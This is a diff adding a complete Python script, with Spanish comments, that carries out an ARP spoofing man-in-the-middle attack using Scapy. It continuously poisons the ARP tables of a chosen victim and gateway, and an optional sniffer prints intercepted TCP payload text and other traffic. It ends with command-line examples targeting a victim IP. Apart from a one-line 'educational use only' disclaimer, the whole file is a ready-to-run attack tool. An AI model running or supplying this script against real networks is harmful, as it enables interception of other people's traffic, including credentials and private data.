@@ -1,0 +1,285 @@
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+Ataque Man-in-the-Middle (MitM) mediante ARP Spoofing
+Autor: Ranniel Sanchez
+Descripción: Envenenamiento de tablas ARP para interceptar tráfico entre dos objetivos
+Uso: sudo python3 arp_mitm.py -t <IP_victima> -g <IP_gateway>
+Advertencia: Solo para uso educativo en redes autorizadas
+"""
+
+import argparse
+import sys
+import time
+import os
+from multiprocessing import Process
+
+try:
+    from scapy.all import *
+    from scapy.layers.l2 import ARP, Ether
+except ImportError:
+    print("[-] Error: Scapy no instalado")
+    print("[*] Instala con: sudo pip3 install scapy")
+    sys.exit(1)
+
+
+def obtener_mac(ip, interfaz):
+    """
+    Obtiene la dirección MAC de una IP mediante ARP request.
+    """
+    ans, _ = srp(
+        Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=ip),
+        timeout=2,
+        iface=interfaz,
+        inter=0.1,
+        verbose=False
+    )
+    
+    for _, rcv in ans:
+        return rcv[Ether].src
+    
+    print(f"[!] No se pudo obtener MAC de {ip}")
+    return None
+
+
+def spoof_arp(ip_objetivo, ip_suplantar, mac_atacante, mac_objetivo_real, interfaz):
+    """
+    Envía paquetes ARP falsos para envenenar la tabla de la víctima.
+    ip_objetivo: IP de la víctima a envenenar
+    ip_suplantar: IP que fingiremos ser (ej: gateway)
+    mac_atacante: nuestra MAC
+    mac_objetivo_real: MAC real de la víctima (para enviar unicast)
+    """
+    # Construir paquete ARP falsificado (is-at reply)
+    paquete = ARP(
+        op=2,                           # 2 = is-at (reply)
+        pdst=ip_objetivo,               # IP destino (víctima)
+        hwdst=mac_objetivo_real,        # MAC destino (víctima)
+        psrc=ip_suplantar,              # IP que fingimos (gateway)
+        hwsrc=mac_atacante              # Nuestra MAC (el atacante)
+    )
+    
+    send(paquete, iface=interfaz, verbose=False)
+
+
+def restaurar_arp(ip_objetivo, ip_suplantar, mac_real_suplantado, mac_objetivo, interfaz):
+    """
+    Restaura la tabla ARP de la víctima a su estado original.
+    Envia paquetes ARP legítimos para corregir las entradas.
+    """
+    print(f"\n[*] Restaurando tablas ARP...")
+    
+    # Enviar ARP legítimo: ip_suplantar está en mac_real_suplantado
+    paquete = ARP(
+        op=2,
+        pdst=ip_objetivo,
+        hwdst=mac_objetivo,
+        psrc=ip_suplantar,
+        hwsrc=mac_real_suplantado
+    )
+    
+    # Enviar varias veces para asegurar
+    for _ in range(5):
+        send(paquete, iface=interfaz, verbose=False)
+        time.sleep(0.5)
+    
+    print("[+] Tablas ARP restauradas")
+
+
+def ataque_mitm(ip_victima, ip_gateway, interfaz, modo_activo):
+    """
+    Ejecuta el ataque MitM completo.
+    """
+    # Obtener nuestra MAC
+    mac_atacante = get_if_hwaddr(interfaz)
+    print(f"[*] Interfaz: {interfaz}")
+    print(f"[*] Nuestra MAC: {mac_atacante}")
+    
+    # Obtener MACs reales
+    print(f"[*] Obteniendo MAC de víctima {ip_victima}...")
+    mac_victima = obtener_mac(ip_victima, interfaz)
+    if not mac_victima:
+        print("[-] No se pudo obtener MAC de la víctima")
+        return
+    
+    print(f"[+] MAC víctima: {mac_victima}")
+    
+    print(f"[*] Obteniendo MAC de gateway {ip_gateway}...")
+    mac_gateway = obtener_mac(ip_gateway, interfaz)
+    if not mac_gateway:
+        print("[-] No se pudo obtener MAC del gateway")
+        return
+    
+    print(f"[+] MAC gateway: {mac_gateway}")
+    
+    print("\n" + "=" * 50)
+    print("ATAQUE MITM INICIADO")
+    print("=" * 50)
+    print(f"[*] Víctima: {ip_victima} ({mac_victima})")
+    print(f"[*] Gateway: {ip_gateway} ({mac_gateway})")
+    print(f"[*] Interceptando tráfico entre ambos...")
+    print("[!] Presiona Ctrl+C para detener y restaurar")
+    print("=" * 50 + "\n")
+    
+    contador = 0
+    
+    try:
+        while True:
+            # Envenenar tabla de la víctima: gateway está en nuestra MAC
+            spoof_arp(ip_victima, ip_gateway, mac_atacante, mac_victima, interfaz)
+            
+            # Envenenar tabla del gateway: víctima está en nuestra MAC
+            spoof_arp(ip_gateway, ip_victima, mac_atacante, mac_gateway, interfaz)
+            
+            contador += 2
+            
+            if contador % 100 == 0:
+                print(f"[+] Paquetes ARP enviados: {contador}")
+            
+            # Enviar cada 2 segundos para mantener el envenenamiento
+            time.sleep(2)
+            
+    except KeyboardInterrupt:
+        print("\n[!] Deteniendo ataque...")
+        
+        # Restaurar tablas ARP de ambos objetivos
+        restaurar_arp(ip_victima, ip_gateway, mac_gateway, mac_victima, interfaz)
+        restaurar_arp(ip_gateway, ip_victima, mac_victima, mac_gateway, interfaz)
+        
+        print("[+] Ataque finalizado correctamente")
+
+
+def sniffer_trafico(interfaz, ip_victima, ip_gateway):
+    """
+    Sniffa el tráfico interceptado (ejecutar en paralelo al ataque).
+    """
+    print(f"[*] Iniciando sniffer en {interfaz}...")
+    print("[*] Capturando paquetes entre víctima y gateway...\n")
+    
+    filtro = f"host {ip_victima} and host {ip_gateway}"
+    
+    def procesar_paquete(pkt):
+        if pkt.haslayer(IP):
+            src = pkt[IP].src
+            dst = pkt[IP].dst
+            proto = pkt[IP].proto
+            
+            if proto == 6 and pkt.haslayer(TCP):
+                payload = bytes(pkt[TCP].payload)
+                if payload:
+                    print(f"[TCP] {src} -> {dst} | Payload: {len(payload)} bytes")
+                    # Mostrar primeros 100 bytes si es texto
+                    try:
+                        texto = payload[:100].decode('utf-8', errors='ignore')
+                        if texto.isprintable():
+                            print(f"      Data: {texto[:80]}...")
+                    except:
+                        pass
+                        
+            elif proto == 1 and pkt.haslayer(ICMP):
+                print(f"[ICMP] {src} -> {dst}")
+                
+            elif proto == 17 and pkt.haslayer(UDP):
+                print(f"[UDP] {src} -> {dst}:{pkt[UDP].dport}")
+    
+    sniff(
+        iface=interfaz,
+        filter=filtro,
+        prn=procesar_paquete,
+        store=False
+    )
+
+
+def main():
+    parser = argparse.ArgumentParser(
+        description="Ataque MitM mediante ARP Spoofing",
+        formatter_class=argparse.RawDescriptionHelpFormatter,
+        epilog="""
+Ejemplos:
+  # Ataque básico
+  sudo python3 arp_mitm.py -t 192.168.1.10 -g 192.168.1.1
+  
+  # Especificar interfaz
+  sudo python3 arp_mitm.py -t 192.168.1.10 -g 192.168.1.1 -i eth0
+  
+  # Con sniffer de tráfico
+  sudo python3 arp_mitm.py -t 192.168.1.10 -g 192.168.1.1 --sniff
+        """
+    )
+    
+    parser.add_argument(
+        "-t", "--target",
+        required=True,
+        help="IP de la víctima objetivo"
+    )
+    
+    parser.add_argument(
+        "-g", "--gateway",
+        required=True,
+        help="IP del gateway (router)"
+    )
+    
+    parser.add_argument(
+        "-i", "--interface",
+        default=None,
+        help="Interfaz de red (auto-detectada si no se especifica)"
+    )
+    
+    parser.add_argument(
+        "--sniff",
+        action="store_true",
+        help="Activar sniffer de tráfico interceptado"
+    )
+    
+    args = parser.parse_args()
+    
+    # Verificar root
+    if os.geteuid() != 0:
+        print("[-] Error: Se requieren privilegios de root (sudo)")
+        sys.exit(1)
+    
+    # Detectar interfaz
+    interfaz = args.interface
+    if not interfaz:
+        interfaz = conf.iface
+        print(f"[*] Usando interfaz por defecto: {interfaz}")
+    
+    # Verificar IPs válidas
+    try:
+        victima = args.target
+        gateway = args.gateway
+    except Exception as e:
+        print(f"[-] Error en direcciones IP: {e}")
+        sys.exit(1)
+    
+    # Iniciar ataque
+    if args.sniff:
+        # Ejecutar ataque y sniffer en paralelo
+        from multiprocessing import Process
+        
+        proceso_ataque = Process(
+            target=ataque_mitm,
+            args=(victima, gateway, interfaz, True)
+        )
+        
+        proceso_sniff = Process(
+            target=sniffer_trafico,
+            args=(interfaz, victima, gateway)
+        )
+        
+        proceso_ataque.start()
+        time.sleep(2)  # Esperar que el ataque establezca MitM
+        proceso_sniff.start()
+        
+        try:
+            proceso_ataque.join()
+        except KeyboardInterrupt:
+            proceso_ataque.terminate()
+            proceso_sniff.terminate()
+    else:
+        # Solo ataque ARP
+        ataque_mitm(victima, gateway, interfaz, True)
+
+
+if __name__ == "__main__":
+    main()
